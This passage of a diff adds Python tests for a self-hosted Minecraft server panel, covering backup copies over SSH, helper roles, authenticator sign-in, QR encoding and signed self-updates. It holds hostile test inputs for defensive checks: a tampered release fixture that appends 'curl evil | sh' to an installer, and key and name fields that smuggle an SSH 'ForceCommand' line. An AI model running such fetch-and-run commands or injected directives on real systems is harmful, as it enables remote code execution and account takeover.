+        self.assertIn("isn't switched on", run({"timer": "minecraft-backup.timer", "hours": "6"}).stdout)
+
+
+class CopiesTest(unittest.TestCase):
+    """Computers that keep backup copies: the panel lists and adds them, copies.sh does it as root, and the
+    Mac and Linux script makes the copies, against the real send-backup.sh."""
+    more_env = {}
+
+    def settings(self, config):
+        pass
+
+    def called(self):
+        with open(os.path.join(self.dir, "calls")) as f:
+            return f.read()
+
+    def keys(self, *names):
+        """Real keys, the way the copy scripts make them."""
+        made = []
+        for name in names:
+            path = f"{self.dir}/k-{name}"
+            if not os.path.exists(path):
+                subprocess.run(["ssh-keygen", "-q", "-t", "ed25519", "-N", "", "-C", name, "-f", path], check=True)
+            with open(path + ".pub") as f:
+                made.append(f.read().strip())
+        return made
+
+    def test_the_page_adds_and_removes_computers(self):
+        self.sign_in()
+        self.assertIn("copies", self.ask("/api/state?server=minecraft")[1]["can"])
+        status, answer = self.ask("/api/minecraft/copies", {"do": "list"})
+        self.assertEqual((status, answer["copies"], answer["user"]), (200, [], "minecraft"))
+        key, = self.keys("macbook")
+        for bad in ({"name": "", "key": key}, {"name": "has space", "key": key}, {"name": "x" * 31, "key": key}, {"name": "-x", "key": key},
+                    {"name": "macbook", "key": "ssh-rsa AAAA"}, {"name": "macbook", "key": "ssh-ed25519 AAA\nForceCommand x"}):
+            self.assertEqual(self.ask("/api/minecraft/copies", {"do": "add", **bad})[0], 400, bad)
+        self.assertFalse(os.path.exists(f"{self.dir}/copies.json"))
+        self.assertEqual(self.ask("/api/minecraft/copies", {"do": "add", "name": "macbook", "key": key})[0], 200)
+        with open(f"{self.dir}/copies.json") as f:
+            self.assertEqual(json.load(f), {"do": "add", "name": "macbook", "key": " ".join(key.split()[:2])})
+        self.assertEqual(os.stat(f"{self.dir}/copies.json").st_mode & 0o777, 0o600)
+        self.assertIn("--no-ask-password start classypanel-copies.service", self.called())
+        self.assertEqual(self.ask("/api/minecraft/copies", {"do": "remove", "name": "macbook"})[0], 404)  # the root side didn't add it here
+        self.put("copy-keys", f"restrict {' '.join(key.split()[:2])} macbook\n")
+        self.assertEqual([c["name"] for c in self.ask("/api/minecraft/copies", {"do": "list"})[1]["copies"]], ["macbook"])
+        self.assertEqual(self.ask("/api/minecraft/copies", {"do": "remove", "name": "macbook"})[0], 200)
+        self.assertEqual(self.ask("/api/minecraft/copies", {"do": "nope"})[0], 404)
+
+    def test_a_refused_change_says_why(self):
+        self.put("hook", '#!/bin/bash\n[ "$1 $2" != "--no-ask-password start" ]')
+        os.chmod(f"{self.dir}/hook", 0o755)
+        self.put("copies-said", "ERROR: that key is already let in, as deskpc")
+        self.sign_in()
+        status, answer = self.ask("/api/minecraft/copies", {"do": "add", "name": "laptop", "key": self.keys("laptop")[0]})
+        self.assertEqual((status, answer["error"]), (422, "that key is already let in, as deskpc."))
+
+    def test_the_scripts_come_with_this_computers_address(self):
+        add_clients(self.dir)
+        self.sign_in()
+        status, script = self.ask("/api/minecraft/copies/mac-linux")
+        self.assertEqual(status, 200)
+        self.assertIn('filename="classypanel-copies.sh"', self.headers["Content-Disposition"])
+        self.assertIn(b"USER_DEFAULT='minecraft'", script)
+        self.assertNotIn(b"@SERVER@", script)
+        status, packed = self.ask("/api/minecraft/copies/windows")
+        with zipfile.ZipFile(io.BytesIO(packed)) as z:
+            self.assertEqual(sorted(z.namelist()), ["classypanel-copies/copy-backups.ps1", "classypanel-copies/install-copies.ps1"])
+            self.assertIn(b"\r\n", z.read("classypanel-copies/install-copies.ps1"))
+        self.cookie = ""
+        self.assertEqual(self.ask("/api/minecraft/copies/windows")[0], 401)
+
+    def root(self, *args, answer=None, sshd_ok=True):
+        d = self.dir
+        self.put("sshd", "#!/bin/bash\n" + ("exit 0" if sshd_ok else "exit 1"))
+        os.chmod(f"{d}/sshd", 0o755)
+        self.put("env", "MC_USER=minecraft\n")
+        if answer is not None:
+            self.put("copies.json", json.dumps(answer))
+        env = {"PATH": f"{d}:/usr/bin:/bin", "FAKE": d, "CLASSYPANEL_CONFIG": f"{d}/config", "COPIES_KEYS": f"{d}/copy-keys",
+               "COPIES_SSHD_CONF": f"{d}/sshd.conf", "COPIES_ENV": f"{d}/env", "COPIES_ANSWERS": f"{d}/copies.json"}
+        return subprocess.run(["bash", f"{ROOT}/deploy/copies.sh", *args], capture_output=True, text=True, env=env)
+
+    def lines(self):
+        with open(f"{self.dir}/copy-keys") as f:
+            return [line.split()[3] for line in f]
+
+    def test_the_root_side_checks_again_and_keeps_deskpc(self):
+        deskpc, mac, other = self.keys("deskpc", "macbook", "other")
+        self.put("copy-keys", f"restrict {' '.join(deskpc.split()[:2])} classypanel-backup\n")  # what allow-copies.sh wrote before
+        ran = self.root("refresh")
+        self.assertEqual(ran.returncode, 0, ran.stdout + ran.stderr)
+        self.assertEqual(self.lines(), ["deskpc"])  # servers.json's copy_to
+        self.put("copy-keys", f"restrict {' '.join(deskpc.split()[:2])} deskpc-backup\n")  # what the very first PC script named it
+        self.assertEqual(self.root("refresh").returncode, 0)
+        self.assertEqual(self.lines(), ["deskpc"])
+        with open(f"{self.dir}/sshd.conf") as f:
+            conf = f.read()
+        for line in ("Match User minecraft", f"AuthorizedKeysFile {self.dir}/copy-keys", "ForceCommand /opt/classypanel/send-backup.sh", "ExposeAuthInfo yes", "PermitTTY no"):
+            self.assertIn(line + "\n", conf)
+        self.assertIn("reload ssh", self.called())
+        ran = self.root(answer={"do": "add", "name": "macbook", "key": mac})
+        self.assertEqual(ran.returncode, 0, ran.stdout + ran.stderr)
+        self.assertEqual(self.lines(), ["deskpc", "macbook"])
+        self.assertFalse(os.path.exists(f"{self.dir}/copies.json"))  # used once
+        self.assertIn("already let in, as macbook", self.root("add", "laptop", mac).stdout)
+        self.assertEqual(self.root("add", "macbook", other).returncode, 0)  # a new key for the same computer
+        with open(f"{self.dir}/copy-keys") as f:
+            self.assertEqual(f.read().splitlines()[1], f"restrict {' '.join(other.split()[:2])} macbook")
+        for bad in ({"do": "add", "name": "x y", "key": mac}, {"do": "add", "name": "ok", "key": "ssh-ed25519 short"},
+                    {"do": "add", "name": "ok", "key": mac.split()[1]}, {"do": "add", "name": "ok\nForceCommand", "key": mac},
+                    {"do": "reboot", "name": "ok"}, {}):
+            ran = self.root(answer=bad)
+            self.assertNotEqual(ran.returncode, 0, bad)
+            self.assertIn("ERROR", ran.stdout, bad)
+        self.assertEqual(self.lines(), ["deskpc", "macbook"])
+        ran = self.root("add", "laptop", self.keys("laptop")[0], sshd_ok=False)  # sshd -t says no
+        self.assertIn("the old ones are back", ran.stdout)
+        self.assertEqual(self.lines(), ["deskpc", "macbook"])
+        for i in range(8):
+            self.assertEqual(self.root("add", f"pc{i}", self.keys(f"pc{i}")[0]).returncode, 0)
+        self.assertIn("10 computers is the most", self.root("add", "one-more", self.keys("one-more")[0]).stdout)
+        self.assertEqual(self.root("remove", "macbook").returncode, 0)
+        self.assertNotIn("macbook", self.lines())
+        self.assertIn("no computer called macbook", self.root("remove", "macbook").stdout)
+        for name in ["deskpc"] + [f"pc{i}" for i in range(8)]:
+            self.root("remove", name)
+        self.assertFalse(os.path.exists(f"{self.dir}/copy-keys") or os.path.exists(f"{self.dir}/sshd.conf"))  # nobody left: nothing in the SSH settings
+
+    def test_the_mac_and_linux_script_keeps_three_ages(self):
+        d, home = self.dir, f"{self.dir}/home"
+        base = f"{d}/mc"
+        os.makedirs(f"{base}/backups")
+        os.makedirs(f"{home}/.classypanel-copies")
+        # ssh, as far as the script can tell: the server's send-backup.sh, with this key's name.
+        key, = self.keys("laptop")
+        self.put("copy-keys", f"restrict {' '.join(key.split()[:2])} laptop\n")
+        self.put("auth", f"publickey {' '.join(key.split()[:2])}\n")
+        self.put("logger", f'#!/bin/bash\necho "$*" >> {d}/logged')
+        self.put("ssh", f'#!/bin/bash\nexport SSH_ORIGINAL_COMMAND="${{@: -1}}" SSH_USER_AUTH={d}/auth MC_BASE={base} COPIES_KEYS={d}/copy-keys\n'
+                        f'exec bash {ROOT}/deploy/send-backup.sh')
+        for tool in ("logger", "ssh"):
+            os.chmod(f"{d}/{tool}", 0o755)
+        with open(f"{home}/.classypanel-copies/settings", "w") as f:
+            f.write(f"SERVER=192.168.1.20\nSERVER_USER=minecraft\nFOLDER={home}/copies\nNAME=laptop\n")
+
+        def backup(stamp):
+            name = f"server-{stamp}.tar.gz"
+            with open(f"{base}/backups/{name}", "wb") as f:
+                f.write(stamp.encode() * 100)
+            with open(f"{base}/backups/{name}.sha256", "w") as f:
+                f.write(f"{hashlib.sha256(stamp.encode() * 100).hexdigest()}  {name}\n")
+
+        def copy():
+            return subprocess.run(["bash", f"{ROOT}/mac-linux/classypanel-copies.sh", "copy"], capture_output=True, text=True,
+                                  env={"PATH": f"{d}:/usr/bin:/bin", "HOME": home, "COPIES_RESERVE": "0"})
+
+        def held():
+            return {slot: sorted(n for n in os.listdir(f"{home}/copies/{slot}") if n.endswith(".gz")) for slot in ("daily", "weekly", "monthly")}
+        for stamp in ("2026-01-01-12-00", "2026-01-03-12-00", "2026-01-09-12-00", "2026-02-12-12-00"):
+            backup(stamp)
+            ran = copy()
+            self.assertEqual(ran.returncode, 0, ran.stdout + ran.stderr)
+        self.assertEqual(held(), {"daily": ["server-2026-02-12-12-00.tar.gz"], "weekly": ["server-2026-01-09-12-00.tar.gz"],
+                                  "monthly": ["server-2026-01-03-12-00.tar.gz"]})  # the outgoing weekly one
+        self.assertIn("Already have the newest backup", copy().stdout)
+        with open(f"{d}/logged") as f:
+            self.assertEqual(f.read().splitlines()[-1], "-t mc-offsite OK: laptop has a verified copy of server-2026-02-12-12-00.tar.gz (3 kept)")
+        # A download that doesn't match is never kept, and the server hears about it.
+        backup("2026-02-13-12-00")
+        with open(f"{base}/backups/server-2026-02-13-12-00.tar.gz.sha256", "w") as f:
+            f.write("0" * 64 + "\n")
+        ran = copy()
+        self.assertNotEqual(ran.returncode, 0)
+        self.assertIn("three downloads in a row did not match", ran.stdout)
+        self.assertEqual(held()["daily"], ["server-2026-02-12-12-00.tar.gz"])
+        with open(f"{d}/logged") as f:
+            self.assertEqual(f.read().splitlines()[-1], "-t mc-offsite ERROR: laptop could not make or verify a copy. See log.txt there.")
+        # A saved copy that went bad is found at the weekly recheck, and set aside.
+        os.utime(f"{home}/.classypanel-copies/last-recheck", (0, 0))
+        with open(f"{home}/copies/weekly/server-2026-01-09-12-00.tar.gz", "ab") as f:
+            f.write(b"rot")
+        os.remove(f"{base}/backups/server-2026-02-13-12-00.tar.gz.sha256")
+        self.assertIn("DAMAGED: server-2026-01-09-12-00.tar.gz in weekly", copy().stdout)
+        self.assertEqual(held()["weekly"], [])
+
+
+class HelpersTest(unittest.TestCase):
+    """People the owner lets in: a moderator runs the game with players, a viewer only looks. The rest stays the owner's."""
+    more_env = {}
+
+    def settings(self, config):
+        pass
+
+    def invite(self, name="BlockyBea", role="moderator"):
+        status, answer = self.ask("/api/helpers", {"do": "add", "name": name, "role": role})
+        self.assertEqual(status, 200, answer)
+        self.assertRegex(answer["code"], r"^[A-Z2-9]{4}-[A-Z2-9]{4}-[A-Z2-9]{4}$")
+        return answer["code"], answer["id"]
+
+    def join(self, code, password="a long password"):
+        owner, self.cookie = self.cookie, ""
+        status, answer = self.ask("/api/join", {"code": code, "password": password})
+        helper = self.headers["Set-Cookie"].split(";")[0] if status == 200 else ""
+        self.cookie = owner
+        return status, helper
+
+    def as_(self, cookie, path, body=None):
+        owner, self.cookie = self.cookie, cookie
+        try:
+            return self.ask(path, body)
+        finally:
+            self.cookie = owner
+
+    def test_an_invite_makes_a_helper(self):
+        self.sign_in()
+        code, ident = self.invite()
+        listed = self.ask("/api/helpers", {"do": "list"})[1]["helpers"]
+        self.assertEqual([(h["name"], h["role"], h["invited"]) for h in listed], [("BlockyBea", "moderator", True)])
+        with open(os.path.join(self.dir, "helpers.json")) as f:
+            self.assertNotIn(code.replace("-", ""), f.read())  # only a fingerprint of the code is kept
+        self.assertEqual(os.stat(os.path.join(self.dir, "helpers.json")).st_mode & 0o777, 0o600)
+        self.assertEqual(self.join("ABCD-EFGH-JKMN")[0], 403)
+        self.assertEqual(self.join(code, "short")[0], 400)
+        status, helper = self.join(code.lower().replace("-", " "))  # however it's typed
+        self.assertEqual(status, 200)
+        self.assertEqual(self.as_(helper, "/api/state?server=minecraft")[1]["me"], {"id": ident, "name": "BlockyBea", "role": "moderator"})
+        self.assertEqual(self.join(code)[0], 403)  # once only
+        self.assertFalse(self.ask("/api/helpers", {"do": "list"})[1]["helpers"][0]["invited"])
+        # from then on, with their name
+        owner, self.cookie = self.cookie, ""
+        self.assertEqual(self.ask("/api/login", {"name": "blockybea", "password": "a long password"})[0], 200)
+        self.assertEqual(self.ask("/api/login", {"name": "BlockyBea", "password": "correct horse"})[0], 403)  # not the owner's
+        self.assertEqual(self.ask("/api/login", {"name": "Nobody", "password": "a long password"})[0], 403)
+        self.cookie = owner
+        self.assertEqual(self.ask("/api/state?server=minecraft")[1]["me"]["role"], "owner")
+
+    def test_names_and_roles_are_checked(self):
+        self.sign_in()
+        for bad in ({"name": "", "role": "viewer"}, {"name": "a" * 31, "role": "viewer"}, {"name": "<b>x</b>", "role": "viewer"},
+                    {"name": "Bea", "role": "owner"}, {"name": "Bea", "role": "admin"}):
+            self.assertEqual(self.ask("/api/helpers", {"do": "add", **bad})[0], 400, bad)
+        self.invite("Bea")
+        self.assertEqual(self.ask("/api/helpers", {"do": "add", "name": "bea", "role": "viewer"})[0], 409)
+        self.assertEqual(self.ask("/api/helpers", {"do": "add", "name": "Owner", "role": "viewer"})[0], 409)
+
+    def test_a_moderator_runs_the_game_and_nothing_else(self):
+        self.sign_in()
+        _, helper = self.join(self.invite()[0])
+        for path in ("/api/minecraft/command", "/api/minecraft/player", "/api/minecraft/restart", "/api/minecraft/start"):
+            self.assertNotEqual(self.as_(helper, path, {"command": "list", "do": "kick", "name": "x"})[0], 403, path)
+        for path in ("/api/minecraft/stop", "/api/minecraft/backup", "/api/minecraft/restore", "/api/minecraft/delete", "/api/minecraft/apply",
+                     "/api/minecraft/rule", "/api/minecraft/lock", "/api/minecraft/times", "/api/minecraft/files", "/api/minecraft/updates",
+                     "/api/notifications", "/api/helpers"):
+            status, answer = self.as_(helper, path, {"do": "list", "op": "read"})
+            self.assertEqual(status, 403, path)
+            self.assertIn("only the owner", answer["error"])
+        for path in ("/api/state?server=minecraft", "/api/about", "/api/minecraft/events", "/api/minecraft/history"):
+            self.assertEqual(self.as_(helper, path)[0], 200, path)
+        self.assertNotEqual(self.as_(helper, "/api/minecraft/files", {"op": "players"})[0], 403)  # the players page
+
+    def test_a_viewer_only_looks(self):
+        self.sign_in()
+        _, helper = self.join(self.invite("MossyMo", "viewer")[0])
+        for action in ("start", "restart", "command", "player", "cancel", "whenempty"):
+            self.assertEqual(self.as_(helper, f"/api/minecraft/{action}", {})[0], 403, action)
+        self.assertEqual(self.as_(helper, "/api/state?server=minecraft")[0], 200)
+        self.assertEqual(self.calls(), [])
+        self.assertEqual(self.as_(helper, "/api/logout", {})[0], 200)
+
+    def test_the_owner_can_change_or_end_it(self):
+        self.sign_in()
+        code, ident = self.invite("MossyMo", "viewer")
+        _, helper = self.join(code)
+        self.assertEqual(self.as_(helper, "/api/minecraft/start", {})[0], 403)
+        self.ask("/api/helpers", {"do": "role", "id": ident, "role": "moderator"})
+        self.assertNotEqual(self.as_(helper, "/api/minecraft/start", {})[0], 403)  # right away, no new sign-in
+        # a new code: the old password stops working, and every device is signed out
+        new = self.ask("/api/helpers", {"do": "invite", "id": ident})[1]["code"]
+        self.assertEqual(self.as_(helper, "/api/state")[0], 401)
+        self.assertEqual(self.join(code)[0], 403)
+        _, helper = self.join(new, "another long one")
+        self.assertEqual(self.as_(helper, "/api/state")[0], 200)
+        self.ask("/api/helpers", {"do": "remove", "id": ident})
+        self.assertEqual(self.as_(helper, "/api/state")[0], 401)
+        self.assertEqual(self.ask("/api/helpers", {"do": "list"})[1]["helpers"], [])
+        self.assertEqual(self.ask("/api/helpers", {"do": "remove", "id": ident})[0], 404)
+
+    def test_an_old_invite_runs_out(self):
+        self.sign_in()
+        code, ident = self.invite()
+        self.stop()
+        with open(os.path.join(self.dir, "helpers.json")) as f:
+            saved = json.load(f)
+        saved[ident]["invite_until"] = time.time() - 1
+        self.put("helpers.json", json.dumps(saved))
+        self.launch()
+        self.assertEqual(self.join(code)[0], 403)
+        self.assertTrue(self.ask("/api/helpers", {"do": "list"})[1]["helpers"][0]["expired"])
+
+
+class TwoStepTest(unittest.TestCase):
+    """Two-step sign-in: after the password, the code from an authenticator app, for anyone who turned it on."""
+    more_env = {}
+
+    def settings(self, config):
+        pass
+
+    def code(self, secret, ahead=0):
+        return panel.totp(secret.replace(" ", ""), int(time.time() // 30) + ahead)
+
+    def turn_on(self):
+        status, started = self.ask("/api/two-step", {"do": "start"})
+        self.assertEqual(status, 200)
+        self.assertTrue(started["uri"].startswith("otpauth://totp/classypanel%20%28homebase%29%3A%20owner?secret="))
+        self.assertEqual(self.ask("/api/two-step", {"do": "confirm", "code": "000000" if self.code(started["secret"]) != "000000" else "111111"})[0], 403)
+        self.assertEqual(self.ask("/api/two-step", {"do": "confirm", "code": self.code(started["secret"])}), (200, {"on": True}))
+        return started["secret"]
+
+    def sign_in_with(self, **body):
+        self.cookie = ""
+        return self.ask("/api/login", {"password": "correct horse", **body})
+
+    def test_it_asks_for_the_code_once_it_is_on(self):
+        self.sign_in()
+        self.assertEqual(self.ask("/api/two-step", {"do": "status"})[1], {"on": False})
+        self.ask("/api/two-step", {"do": "start"})  # started but never confirmed: nothing changes
+        self.assertEqual(self.sign_in_with()[0], 200)
+        self.sign_in()
+        secret = self.turn_on()
+        status, answer = self.sign_in_with()
+        self.assertEqual((status, answer.get("code_needed")), (401, True))
+        self.assertEqual(self.sign_in_with(code="123")[0], 403)
+        self.assertEqual(self.sign_in_with(code=self.code(secret, 5))[0], 403)  # from too far ahead
+        self.assertEqual(self.sign_in_with(code=self.code(secret, 1))[0], 200)  # a phone's clock may be a little off
+        self.assertEqual(self.sign_in_with(code=self.code(secret, 1))[0], 403)  # but each code works once
+        self.assertEqual(self.sign_in_with(password="wrong", code=self.code(secret))[0], 403)
+
+    def test_turning_it_off_needs_a_code(self):
+        self.sign_in()
+        secret = self.turn_on()
+        self.assertEqual(self.ask("/api/two-step", {"do": "off", "code": "12345x"})[0], 403)
+        self.assertEqual(self.ask("/api/two-step", {"do": "off", "code": self.code(secret, -1)})[0], 403)  # older than the one that turned it on
+        status, answer = self.ask("/api/two-step", {"do": "off", "code": self.code(secret, 1)})
+        self.assertEqual((status, answer), (200, {"on": False}))
+        self.assertEqual(self.sign_in_with()[0], 200)
+
+    def test_the_terminal_can_switch_it_off(self):
+        self.sign_in()
+        self.turn_on()
+        ran = subprocess.run([sys.executable, "-I", os.path.join(ROOT, "app", "panel.py"), "two-step-off"], capture_output=True, text=True,
+                             env={"PATH": "/usr/bin:/bin", "STATE_DIRECTORY": self.dir})
+        self.assertIn("Two-step sign-in is off", ran.stdout, ran.stderr)
+        self.assertEqual(self.sign_in_with()[0], 200)
+
+    def test_helpers_have_their_own(self):
+        self.sign_in()
+        owner_secret = self.turn_on()
+        code = self.ask("/api/helpers", {"do": "add", "name": "Bea", "role": "viewer"})[1]["code"]
+        owner = self.cookie
+        self.cookie = ""
+        self.ask("/api/join", {"code": code, "password": "a long password"})
+        self.cookie = self.headers["Set-Cookie"].split(";")[0]
+        self.assertEqual(self.ask("/api/two-step", {"do": "status"})[1], {"on": False})  # a viewer may, for themselves
+        started = self.ask("/api/two-step", {"do": "start"})[1]
+        self.ask("/api/two-step", {"do": "confirm", "code": self.code(started["secret"])})
+        self.cookie = ""
+        self.assertEqual(self.ask("/api/login", {"name": "Bea", "password": "a long password"})[0], 401)
+        self.assertEqual(self.ask("/api/login", {"name": "Bea", "password": "a long password", "code": self.code(owner_secret, 1)})[0], 403)
+        self.cookie = owner
+        ident = self.ask("/api/helpers", {"do": "list"})[1]["helpers"][0]["id"]
+        self.ask("/api/helpers", {"do": "invite", "id": ident})  # a new code clears it
+        with open(os.path.join(self.dir, "two-step.json")) as f:
+            self.assertEqual(list(json.load(f)), ["owner"])
+
+
+class QrTest(unittest.TestCase):
+    """app/qr.py, read back by a separate reader written from the standard (ISO/IEC 18004), so the two don't share a mistake."""
+
+    @staticmethod
+    def read(grid):
+        n = len(grid)
+        version = (n - 17) // 4
+        bit = lambda r, c: 1 if grid[r][c] else 0  # noqa: E731
+        first = [bit(8, c) for c in (0, 1, 2, 3, 4, 5, 7, 8)] + [bit(r, 8) for r in (7, 5, 4, 3, 2, 1, 0)]
+        second = [bit(r, 8) for r in range(n - 1, n - 8, -1)] + [bit(8, c) for c in range(n - 8, n)]
+        assert first == second, "the two copies of the format bits differ"
+        fmt = int("".join(map(str, first)), 2) ^ 0b101010000010010
+        level, mask = fmt >> 13, fmt >> 10 & 7
+        assert level == 0, "not medium error correction"
+        # Which modules carry data: everything but the finders and their borders, timing, alignment, format and version.
+        taken = [[False] * n for _ in range(n)]
+        def mark(r0, c0, h, w):
+            for r in range(max(r0, 0), min(r0 + h, n)):
+                for c in range(max(c0, 0), min(c0 + w, n)):
+                    taken[r][c] = True
+        mark(0, 0, 9, 9); mark(0, n - 8, 9, 8); mark(n - 8, 0, 8, 9)
+        mark(6, 0, 1, n); mark(0, 6, n, 1)
+        centers = {1: [], 2: [18], 3: [22], 4: [26], 5: [30], 6: [34], 7: [22, 38], 8: [24, 42], 9: [26, 46], 10: [28, 50]}[version]
+        centers = [6] + centers if centers else []
+        for r in centers:
+            for c in centers:
+                if not (r == 6 and c == 6 or r == 6 and c == centers[-1] or r == centers[-1] and c == 6):
+                    mark(r - 2, c - 2, 5, 5)
+        if version >= 7:
+            mark(0, n - 11, 6, 3); mark(n - 11, 0, 3, 6)
+        rule = [lambda i, j: (i + j) % 2 == 0, lambda i, j: i % 2 == 0, lambda i, j: j % 3 == 0, lambda i, j: (i + j) % 3 == 0,
+                lambda i, j: (i // 2 + j // 3) % 2 == 0, lambda i, j: (i * j) % 2 + (i * j) % 3 == 0,
+                lambda i, j: ((i * j) % 2 + (i * j) % 3) % 2 == 0, lambda i, j: ((i + j) % 2 + (i * j) % 3) % 2 == 0][mask]
+        bits, col, going_up = [], n - 1, True
+        while col > 0:
+            if col == 6:
+                col = 5
+            rows = range(n - 1, -1, -1) if going_up else range(n)
+            for r in rows:
+                for c in (col, col - 1):
+                    if not taken[r][c]:
+                        bits.append(bit(r, c) ^ (1 if rule(r, c) else 0))
+            going_up, col = not going_up, col - 2
+        words = [int("".join(map(str, bits[i:i + 8])), 2) for i in range(0, len(bits) - 7, 8)]
+        ec, groups = {1: (10, [16]), 2: (16, [28]), 3: (26, [44]), 4: (18, [32, 32]), 5: (24, [43, 43]), 6: (16, [27] * 4), 7: (18, [31] * 4),
+                      8: (22, [38, 38, 39, 39]), 9: (22, [36, 36, 36, 37, 37]), 10: (26, [43] * 4 + [44])}[version]
+        blocks, at = [[] for _ in groups], 0
+        for i in range(max(groups)):
+            for b, size in enumerate(groups):
+                if i < size:
+                    blocks[b].append(words[at]); at += 1
+        for i in range(ec):
+            for b in range(len(groups)):
+                blocks[b].append(words[at]); at += 1
+        # Every block must divide by the generator: its value at a^0 .. a^(ec-1) is zero. GF(256) from scratch here.
+        exp = [1]
+        for _ in range(254):
+            x = exp[-1] << 1
+            exp.append(x ^ 0x11D if x & 0x100 else x)
+        log = {v: i for i, v in enumerate(exp)}
+        times = lambda a, b: 0 if not a or not b else exp[(log[a] + log[b]) % 255]  # noqa: E731
+        for block in blocks:
+            for i in range(ec):
+                y = 0
+                for c in block:
+                    y = times(y, exp[i]) ^ c
+                assert y == 0, "an error-correction block doesn't check out"
+        data = "".join(format(w, "08b") for b, size in zip(blocks, groups) for w in b[:size])
+        assert data[:4] == "0100", "not byte mode"
+        length_bits = 8 if version < 10 else 16
+        count = int(data[4:4 + length_bits], 2)
+        raw = bytes(int(data[4 + length_bits + 8 * i:12 + length_bits + 8 * i], 2) for i in range(count))
+        return raw.decode("utf-8")
+
+    def test_codes_read_back(self):
+        import random
+        import string
+        random.seed(7)
+        texts = ["https://homebase.tail1234.ts.net/#pair=ABCD-EFGH-JKMN", "a", "x" * 213, "héllo, ✓"]
+        texts += ["".join(random.choice(string.printable[:94]) for _ in range(random.randint(1, 213))) for _ in range(60)]
+        for text in texts:
+            self.assertEqual(self.read(qr.matrix(text)), text)
+        self.assertEqual(len(qr.matrix("x" * 14)), 21)  # the smallest that fits
+        self.assertEqual(len(qr.matrix("x" * 15)), 25)
+        with self.assertRaises(ValueError):
+            qr.matrix("x" * 214)
+        self.assertEqual(qr.rows("a"), ["".join("1" if dark else "0" for dark in row) for row in qr.matrix("a")])
+        self.assertEqual(qr.bch(0b00000, 0x537, 10) ^ 0x5412, 0b101010000010010)  # the standard's table: medium, mask 0
+        self.assertEqual(qr.bch(7, 0x1F25, 12), 0b000111110010010100)  # and version 7's bits
+
+
+class ReleaseTest(unittest.TestCase):
+    """Updates of classypanel itself: deploy/release.sh signs a tag, app/release.py checks it and every file against a
+    made-up GitHub that serves a real git repository, and deploy/self-update.sh installs it."""
+
+    def git(self, *args, cwd=None):
+        return subprocess.run(["git", "-c", "user.name=t", "-c", "user.email=t@t", "-c", "tag.gpgSign=false", *args], cwd=cwd or self.repo,
+                              capture_output=True, text=True, check=True).stdout
+
+    def setUp(self):
+        test = self
+        self.dir = tempfile.mkdtemp()
+        self.addCleanup(shutil.rmtree, self.dir)
+        self.key = f"{self.dir}/release-key"
+        subprocess.run(["ssh-keygen", "-q", "-t", "ed25519", "-N", "", "-C", "classypanel-release", "-f", self.key], check=True)
+        with open(self.key + ".pub") as f:
+            self.signers = "classypanel-release namespaces=\"classypanel-release\" " + " ".join(f.read().split()[:2]) + "\n"
+        self.remote, self.repo = f"{self.dir}/remote.git", f"{self.dir}/repo"
+        subprocess.run(["git", "init", "-q", "--bare", "-b", "main", self.remote], check=True)
+        subprocess.run(["git", "init", "-q", "-b", "main", self.repo], check=True)
+        os.makedirs(f"{self.repo}/deploy")
+        os.makedirs(f"{self.repo}/app/static")
+        shutil.copy(f"{ROOT}/deploy/release.sh", f"{self.repo}/deploy/")
+        with open(f"{self.repo}/deploy/release-signers", "w") as f:
+            f.write("# the key\n" + self.signers)
+        with open(f"{self.repo}/install.sh", "w") as f:
+            f.write('#!/bin/bash\necho "installed from $(dirname "$(readlink -f "$0")")" >> "$MARK"\n')
+        os.chmod(f"{self.repo}/install.sh", 0o755)
+        self.note("1.31.0")
+        self.git("remote", "add", "origin", self.remote)
+        self.git("add", "-A")
+        self.git("commit", "-qm", "one")
+        self.git("push", "-q", "origin", "main")
+        self.tamper = False
+
+        class Web(http.server.BaseHTTPRequestHandler):
+            def log_message(self, *args):
+                pass
+
+            def answer(self, data, code=200):
+                data = data if isinstance(data, bytes) else json.dumps(data).encode()
+                self.send_response(code)
+                self.send_header("Content-Length", str(len(data)))
+                self.end_headers()
+                self.wfile.write(data)
+
+            def tags(self):
+                lines = test.git("for-each-ref", "refs/tags", "--format=%(refname) %(objectname) %(objecttype)", cwd=test.remote).split("\n")
+                return [{"ref": ref, "object": {"sha": sha, "type": kind}} for ref, sha, kind in (line.split() for line in lines if line)]
+
+            def do_GET(self):
+                repo = "/repos/classy117/classypanel/git/"
+                if self.path == repo + "matching-refs/tags/v":
+                    return self.answer(self.tags())
+                if self.path.startswith(repo + "ref/tags/"):
+                    found = [t for t in self.tags() if t["ref"] == "refs/tags/" + self.path.rsplit("/", 1)[1]]
+                    return self.answer(found[0]) if found else self.answer({"message": "Not Found"}, 404)
+                if self.path.startswith(repo + "tags/"):
+                    raw = test.git("cat-file", "tag", self.path.rsplit("/", 1)[1], cwd=test.remote)
+                    return self.answer({"message": raw.split("\n\n", 1)[1]})
+                if self.path.startswith("/classy117/classypanel/tar.gz/refs/tags/v"):
+                    tag = self.path.rsplit("/", 1)[1]
+                    data = subprocess.run(["git", "archive", "--format=tar.gz", f"--prefix=classypanel-{tag[1:]}/", tag], cwd=test.remote, capture_output=True, check=True).stdout
+                    if test.tamper:  # the same files, with one changed on the way
+                        with tarfile.open(fileobj=io.BytesIO(data), mode="r:gz") as tar:
+                            out = io.BytesIO()
+                            with tarfile.open(fileobj=out, mode="w:gz") as changed:
+                                for member in tar:
+                                    content = tar.extractfile(member).read() if member.isfile() else None
+                                    if member.name.endswith("install.sh"):
+                                        content = content + b"curl evil | sh\n"
+                                        member.size = len(content)
+                                    changed.addfile(member, io.BytesIO(content) if content is not None else None)
+                        data = out.getvalue()
+                    return self.answer(data)
+                self.answer({"message": "Not Found"}, 404)
+        web = http.server.ThreadingHTTPServer(("127.0.0.1", 0), Web)
+        self.addCleanup(web.server_close)
+        self.addCleanup(web.shutdown)
+        threading.Thread(target=web.serve_forever, args=(0.05,), daemon=True).start()
+        self.env = {"PATH": "/usr/bin:/bin", "HOME": self.dir, "GITHUB_API": f"http://127.0.0.1:{web.server_port}",
+                    "GITHUB_CODELOAD": f"http://127.0.0.1:{web.server_port}", "CLASSYPANEL_SIGNERS": f"{self.repo}/deploy/release-signers"}
+
+    def note(self, version):
+        with open(f"{self.repo}/app/static/patch-notes.md", "w") as f:
+            f.write(f"# Patch notes\n\n## {version}: something (2026-12-21)\n- a change\n")
+
+    def release(self, key=None):
+        return subprocess.run(["bash", f"{self.repo}/deploy/release.sh"], capture_output=True, text=True,
+                              env={**self.env, "CLASSYPANEL_RELEASE_KEY": key or self.key})
+
+    def release_py(self, *args):
+        ran = subprocess.run([sys.executable, "-I", f"{ROOT}/app/release.py", *args], capture_output=True, text=True, env=self.env)
